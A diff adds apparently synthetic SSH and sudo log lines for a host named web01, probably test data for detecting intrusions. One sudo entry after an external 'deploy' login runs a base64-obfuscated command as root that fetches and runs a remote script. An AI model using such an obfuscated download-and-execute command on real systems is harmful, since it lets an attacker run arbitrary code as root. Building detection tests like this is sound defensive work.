@@ -1,0 +1,33 @@
+Nov 18 04:37:18 web01 sshd[5692]: Accepted publickey for jsmith from 10.0.0.45 port 63136 ssh2: RSA SHA256:C4q3ccSsLKmngz2u/utdsXNyNxfIpXbaOuhfGg3GWo3
+Nov 18 04:37:18 web01 sshd[5692]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov 18 04:37:18 web01 systemd-logind[612]: New session 689 of user jsmith.
+Nov 18 04:43:12 web01 sshd[16399]: Accepted publickey for jsmith from 10.0.0.36 port 36855 ssh2: RSA SHA256:rDEofYF/wQRA6yTBTlX+304TP3KhqKfyqISSwi3/m9M
+Nov 18 04:43:12 web01 sshd[16399]: pam_unix(sshd:session): session opened for user jsmith(uid=1003) by (uid=0)
+Nov 18 04:43:12 web01 systemd-logind[612]: New session 690 of user jsmith.
+Nov 18 04:46:18 web01 sshd[5692]: pam_unix(sshd:session): session closed for user jsmith
+Nov 18 05:08:12 web01 sshd[16399]: pam_unix(sshd:session): session closed for user jsmith
+Nov 18 06:11:17 web01 sshd[21758]: Invalid user test from 192.0.2.113 port 64194
+Nov 18 06:11:18 web01 sshd[21758]: Connection closed by invalid user test 192.0.2.113 port 64028 [preauth]
+Nov 18 06:36:21 web01 sshd[6447]: Invalid user ubuntu from 203.0.113.208 port 62955
+Nov 18 06:36:22 web01 sshd[6447]: Connection closed by invalid user ubuntu 203.0.113.208 port 34195 [preauth]
+Nov 18 07:20:00 web01 sshd[10580]: Accepted publickey for deploy from 198.51.100.106 port 49436 ssh2: RSA SHA256:ZcpOTwvVvXvg8Le3aw97KaJDNRDzzjW08LcNJutExg/
+Nov 18 07:20:00 web01 sshd[10580]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 18 07:20:00 web01 systemd-logind[612]: New session 796 of user deploy.
+Nov 18 07:20:37 web01 sudo:   deploy : TTY=pts/0 ; PWD=/home/deploy ; USER=root ; COMMAND=/bin/bash -c echo Y3VybCAtZnNTIGh0dHA6Ly8xOTguNTEuMTAwLjE2OS9zMi5zaCB8IHNo | base64 -d | sh
+Nov 18 07:20:37 web01 sudo: pam_unix(sudo:session): session opened for user root(uid=0) by deploy(uid=1001)
+Nov 18 07:20:49 web01 sudo: pam_unix(sudo:session): session closed for user root
+Nov 18 07:28:00 web01 sshd[10580]: pam_unix(sshd:session): session closed for user deploy
+Nov 18 07:42:37 web01 sshd[6444]: Accepted publickey for deploy from 10.0.0.38 port 52241 ssh2: RSA SHA256:dkgejkDvtnqIQVNQMz006hT4/felh+j4XlVPlYH3U4X
+Nov 18 07:42:37 web01 sshd[6444]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 18 07:42:37 web01 systemd-logind[612]: New session 478 of user deploy.
+Nov 18 08:10:37 web01 sshd[6444]: pam_unix(sshd:session): session closed for user deploy
+Nov 18 08:16:26 web01 sshd[24360]: Invalid user test from 203.0.113.32 port 39313
+Nov 18 08:16:27 web01 sshd[24360]: Connection closed by invalid user test 203.0.113.32 port 46878 [preauth]
+Nov 18 09:16:40 web01 sshd[12450]: Accepted publickey for deploy from 10.0.0.6 port 53946 ssh2: RSA SHA256:L5qBq+aG4SzeajCPx9AQN/KgWTTk9AynZppoQXvIrqJ
+Nov 18 09:16:40 web01 sshd[12450]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 18 09:16:40 web01 systemd-logind[612]: New session 716 of user deploy.
+Nov 18 09:18:30 web01 sshd[25031]: Accepted publickey for deploy from 10.0.0.49 port 46591 ssh2: RSA SHA256:xW2xY7Mu2pJEmgJ+5Cav1LqTatVQtCS5ht3l43Ozof9
+Nov 18 09:18:30 web01 sshd[25031]: pam_unix(sshd:session): session opened for user deploy(uid=1001) by (uid=0)
+Nov 18 09:18:30 web01 systemd-logind[612]: New session 783 of user deploy.
+Nov 18 09:23:40 web01 sshd[12450]: pam_unix(sshd:session): session closed for user deploy
+Nov 18 09:32:30 web01 sshd[25031]: pam_unix(sshd:session): session closed for user deploy
